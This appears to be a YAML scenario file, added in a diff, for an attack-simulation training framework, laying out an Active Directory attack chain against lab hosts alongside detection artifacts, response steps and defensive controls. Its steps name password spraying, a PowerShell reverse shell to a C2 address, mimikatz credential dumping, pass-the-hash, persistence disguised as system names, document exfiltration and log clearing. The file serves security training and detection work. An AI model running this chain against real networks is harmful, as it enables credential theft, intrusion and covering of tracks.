@@ -1,0 +1,213 @@
+name: "Active Directory Attack Chain"
+description: "Advanced attack chain targeting Windows Active Directory environment with lateral movement and domain compromise"
+difficulty: "advanced"
+author: "Security Training Team"
+version: "1.0"
+
+mitre_attack:
+  - "T1046"      # Network Service Discovery
+  - "T1110.003"  # Brute Force: Password Spraying
+  - "T1078"      # Valid Accounts
+  - "T1003.001"  # OS Credential Dumping: LSASS Memory
+  - "T1550.002"  # Use Alternate Authentication Material: Pass the Hash
+  - "T1021.002"  # Remote Services: SMB/Windows Admin Shares
+  - "T1547.001"  # Boot or Logon Autostart Execution: Registry Run Keys
+  - "T1053.005"  # Scheduled Task/Job: Scheduled Task
+  - "T1567"      # Exfiltration Over Web Service
+
+targets:
+  - hostname: "DC01"
+    ip: "192.168.100.10"
+    os: "windows"
+    role: "domain-controller"
+
+  - hostname: "WORKSTATION01"
+    ip: "192.168.100.20"
+    os: "windows"
+    role: "workstation"
+
+  - hostname: "FILESERVER01"
+    ip: "192.168.100.30"
+    os: "windows"
+    role: "file-server"
+
+steps:
+  - stage: "reconnaissance"
+    module: "port_scan"
+    description: "Scan domain controller for open ports"
+    params:
+      target: "192.168.100.10"
+      ports: "1-10000"
+      scan_type: "quick"
+    timeout: 300
+    mitre_technique: "T1046"
+
+  - stage: "reconnaissance"
+    module: "service_enum"
+    description: "Enumerate AD services (LDAP, Kerberos, SMB)"
+    params:
+      target: "192.168.100.10"
+      ports: [88, 389, 445, 3389]
+    timeout: 300
+    mitre_technique: "T1046"
+
+  - stage: "initial_access"
+    module: "credential_spray"
+    description: "Password spraying attack against AD users"
+    params:
+      target: "192.168.100.10"
+      usernames: ["administrator", "user1", "dbadmin", "backup"]
+      password: "Summer2024!"
+      protocol: "smb"
+    timeout: 600
+    mitre_technique: "T1110.003"
+
+  - stage: "initial_access"
+    module: "reverse_shell"
+    description: "Deploy initial access payload on workstation"
+    params:
+      target: "192.168.100.20"
+      c2_server: "192.168.100.5"
+      port: 443
+      method: "powershell"
+    timeout: 300
+    mitre_technique: "T1059.001"
+
+  - stage: "privilege_escalation"
+    module: "misconfig"
+    description: "Exploit service permissions misconfiguration"
+    params:
+      target: "192.168.100.20"
+      type: "service_permissions"
+    timeout: 300
+    mitre_technique: "T1574.010"
+
+  - stage: "exfiltration"
+    module: "credential_dump"
+    description: "Dump credentials from LSASS memory"
+    params:
+      target: "192.168.100.20"
+      method: "mimikatz"
+      os: "windows"
+    timeout: 300
+    mitre_technique: "T1003.001"
+
+  - stage: "lateral_movement"
+    module: "pass_the_hash"
+    description: "Use dumped credentials for lateral movement to file server"
+    params:
+      source: "192.168.100.20"
+      target: "192.168.100.30"
+      username: "Administrator"
+      hash: "aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0"
+    timeout: 300
+    mitre_technique: "T1550.002"
+
+  - stage: "lateral_movement"
+    module: "smb_relay"
+    description: "SMB relay attack to compromise additional systems"
+    params:
+      target: "192.168.100.30"
+      relay_server: "192.168.100.5"
+    timeout: 300
+    mitre_technique: "T1557.001"
+
+  - stage: "persistence"
+    module: "registry_run"
+    description: "Create registry run key persistence on workstation"
+    params:
+      target: "192.168.100.20"
+      key_name: "WindowsDefender"
+      payload_path: "C:\\Windows\\Temp\\svchost.exe"
+    timeout: 300
+    mitre_technique: "T1547.001"
+
+  - stage: "persistence"
+    module: "scheduled_task"
+    description: "Create scheduled task on domain controller"
+    params:
+      target: "192.168.100.10"
+      task_name: "SystemHealthCheck"
+      command: "C:\\Windows\\Temp\\checker.exe"
+      trigger: "DAILY"
+    timeout: 300
+    mitre_technique: "T1053.005"
+
+  - stage: "exfiltration"
+    module: "data_theft"
+    description: "Exfiltrate sensitive documents from file server"
+    params:
+      target: "192.168.100.30"
+      files: "*.docx,*.xlsx,*.pdf"
+      c2_server: "192.168.100.5"
+      method: "https"
+    timeout: 900
+    mitre_technique: "T1567"
+
+  - stage: "cleanup"
+    module: "log_clear"
+    description: "Clear Windows Event Logs"
+    params:
+      target: "192.168.100.20"
+      log_types: ["Security", "System", "Application"]
+      os: "windows"
+    timeout: 300
+    mitre_technique: "T1070.001"
+
+learning_objectives:
+  - "Understand Active Directory attack methodologies"
+  - "Recognize credential-based attacks (spraying, dumping, Pass-the-Hash)"
+  - "Identify lateral movement techniques in Windows environments"
+  - "Understand persistence mechanisms in Windows"
+  - "Detect domain compromise indicators"
+  - "Learn AD security monitoring best practices"
+
+expected_artifacts:
+  - "Multiple failed authentication attempts in Security Event Log (4625)"
+  - "Successful logon events with network logon type 3 (4624)"
+  - "LSASS process access events (4656, 4663)"
+  - "Mimikatz or similar tool signatures in memory"
+  - "Unusual network connections on port 445 (SMB)"
+  - "New registry run keys in HKCU or HKLM (Registry auditing)"
+  - "Scheduled task creation events (4698)"
+  - "Large outbound data transfers over HTTPS"
+  - "Event log clearing events (1102)"
+  - "Lateral movement via PsExec or similar (Service installation 7045)"
+
+detection_strategies:
+  - "Monitor for multiple authentication failures across multiple accounts (password spray pattern)"
+  - "Alert on unusual LSASS process access"
+  - "Detect Pass-the-Hash via NTLM authentication without Kerberos pre-auth"
+  - "Monitor for lateral movement indicators (admin$ share access, remote service creation)"
+  - "Alert on new scheduled tasks or registry run keys"
+  - "Baseline normal file share access patterns"
+  - "Implement honeypot accounts to detect credential dumping"
+  - "Monitor for event log service stops or clearing"
+  - "Deploy Microsoft ATA/ATP for AD-specific threat detection"
+  - "Use Sysmon for detailed process and network monitoring"
+
+response_recommendations:
+  - "Immediately reset passwords for all potentially compromised accounts"
+  - "Force re-authentication for all active sessions"
+  - "Isolate affected systems from network"
+  - "Review domain admin group membership for unauthorized additions"
+  - "Check for Golden Ticket attacks (Kerberos TGT analysis)"
+  - "Audit all domain controllers for unauthorized changes"
+  - "Review and remove unauthorized scheduled tasks and registry keys"
+  - "Rebuild compromised systems from trusted media"
+  - "Implement temporary account lockout for targeted accounts"
+  - "Conduct full forest-wide security audit"
+
+defensive_controls:
+  - "Implement strong password policies and MFA"
+  - "Deploy Credential Guard and Remote Credential Guard"
+  - "Enable LSASS protection (Protected Process Light)"
+  - "Implement tiered administrative model"
+  - "Use Microsoft LAPS for local admin password management"
+  - "Deploy Windows Defender ATP or similar EDR"
+  - "Enable Advanced Audit Policy settings"
+  - "Implement JEA (Just Enough Administration)"
+  - "Use Privileged Access Workstations (PAWs) for admin tasks"
+  - "Deploy deception technology (honeypots, honeyaccounts)"
+  - "Implement SMB signing and LDAP signing"
+  - "Restrict NTLM authentication where possible"
